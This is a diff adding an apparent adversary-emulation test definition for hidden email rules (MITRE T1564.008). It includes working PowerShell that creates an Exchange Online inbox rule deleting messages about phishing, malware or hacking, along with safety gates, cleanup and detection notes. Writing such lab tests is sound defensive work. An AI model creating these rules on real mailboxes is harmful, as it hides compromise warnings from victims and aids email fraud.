@@ -1,0 +1,104 @@
+attack_technique: T1564.008
+display_name: 'Hide Artifacts: Email Hiding Rules'
+tactics:
+  - stealth
+description: Adversaries create mailbox rules that delete or move messages (security alerts, replies from victims)
+  so their activity goes unnoticed.
+defenses:
+  - Alerting on inbox rules with delete or move actions for security keywords.
+  - Periodic review of mailbox rules.
+tests:
+  - id: 3b1716dc-fda8-4ae7-9ac2-03a6973a8cbb
+    name: Inbox rule that deletes security alerts created in Exchange Online
+    description: Signs in to Exchange Online and creates an inbox rule on a mailbox that deletes messages mentioning
+      phish, malware or hacked, so the victim never sees warnings about the compromise.
+    source:
+      type: art
+      art_guid: 30f7d3d1-78e2-4bf0-9efa-a175b5fce2a9
+      art_name: New-Inbox Rule to Hide E-mail in M365
+      changes: The admin account comes from SIMTEST_M365_USER and SIMTEST_M365_PASSWORD (ART keeps a password in an
+        input) and the change needs confirm_mailbox_change=yes; the rule has a SimTest name (ART's is 'default') and
+        runs only if no rule with it exists; matching messages go to Deleted Items while the rule exists; cleanup
+        removes it; success checks the rule exists.
+    platforms:
+      - m365
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      target_mailbox:
+        description: Lab mailbox. Required.
+        type: string
+        default: ''
+      mail_rulename:
+        description: Rule name.
+        type: string
+        default: SimTest T1564.008 Hide Rule
+      confirm_mailbox_change:
+        description: Set to yes to create the rule.
+        type: string
+        default: 'no'
+    dependencies:
+      - check: if ((Get-Module -ListAvailable ExchangeOnlineManagement) -and $env:SIMTEST_M365_USER -and $env:SIMTEST_M365_PASSWORD)
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        install: Install-Module -Name ExchangeOnlineManagement -Scope CurrentUser -Force
+        description: The ExchangeOnlineManagement module is installed and SIMTEST_M365_USER and SIMTEST_M365_PASSWORD
+          are set (a lab Exchange admin without MFA)
+      - check: |-
+          if (-not "#{target_mailbox}") { exit 1 }
+          $pw = ConvertTo-SecureString -String $env:SIMTEST_M365_PASSWORD -AsPlainText -Force
+          $creds = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_M365_USER, $pw
+          try { Connect-ExchangeOnline -Credential $creds -ShowBanner:$false -ErrorAction Stop } catch { Write-Error "could not sign in to Exchange Online: $_"; exit 1 }
+          $n = @(Get-InboxRule -Mailbox "#{target_mailbox}" -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "#{mail_rulename}" }).Count
+          Disconnect-ExchangeOnline -Confirm:$false
+          if ($n -gt 0) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: A target mailbox is given and has no rule with the name
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_mailbox_change}" -ne "yes") { Write-Error "set confirm_mailbox_change=yes to create the rule"; exit 1 }
+        $pw = ConvertTo-SecureString -String $env:SIMTEST_M365_PASSWORD -AsPlainText -Force
+        $creds = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_M365_USER, $pw
+        try { Connect-ExchangeOnline -Credential $creds -ShowBanner:$false -ErrorAction Stop } catch { Write-Error "could not sign in to Exchange Online: $_"; exit 1 }
+        New-InboxRule -Mailbox "#{target_mailbox}" -Name "#{mail_rulename}" -SubjectOrBodyContainsWords ("phish", "malware", "hacked") -DeleteMessage:$true -Confirm:$false -ErrorAction Stop | Out-Null
+        Set-Content "$env:TEMP\simtest-T1564.008.txt" "#{mail_rulename}"
+        $n = @(Get-InboxRule -Mailbox "#{target_mailbox}" -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "#{mail_rulename}" }).Count
+        Disconnect-ExchangeOnline -Confirm:$false
+        if ($n -lt 1) { exit 1 }
+        Write-Output "Rule #{mail_rulename} created on #{target_mailbox}"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The hiding rule exists on the mailbox.
+    cleanup:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1564.008.txt")) { exit 0 }
+        $pw = ConvertTo-SecureString -String $env:SIMTEST_M365_PASSWORD -AsPlainText -Force
+        $creds = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_M365_USER, $pw
+        try { Connect-ExchangeOnline -Credential $creds -ShowBanner:$false -ErrorAction Stop } catch { Write-Error "could not sign in to Exchange Online: $_"; return }
+        @(Get-InboxRule -Mailbox "#{target_mailbox}" -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "#{mail_rulename}" }) | ForEach-Object { Remove-InboxRule -Mailbox "#{target_mailbox}" -Identity $_.Identity -Confirm:$false }
+        Disconnect-ExchangeOnline -Confirm:$false
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1564.008.txt")) { exit 0 }
+        $pw = ConvertTo-SecureString -String $env:SIMTEST_M365_PASSWORD -AsPlainText -Force
+        $creds = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_M365_USER, $pw
+        try { Connect-ExchangeOnline -Credential $creds -ShowBanner:$false -ErrorAction Stop } catch { Write-Error "could not sign in to Exchange Online: $_"; exit 1 }
+        $n = @(Get-InboxRule -Mailbox "#{target_mailbox}" -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "#{mail_rulename}" }).Count
+        Disconnect-ExchangeOnline -Confirm:$false
+        if ($n -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1564.008.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: New-InboxRule with DeleteMessage or MoveToFolder for words like phish, hacked, security or invoice (unified
+        audit log), especially created by admins or from unusual IPs.
+      false_positives: Users create cleanup rules, but rules hiding security words are a classic BEC sign.
+    references:
+      - https://attack.mitre.org/techniques/T1564/008/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.008/T1564.008.yaml
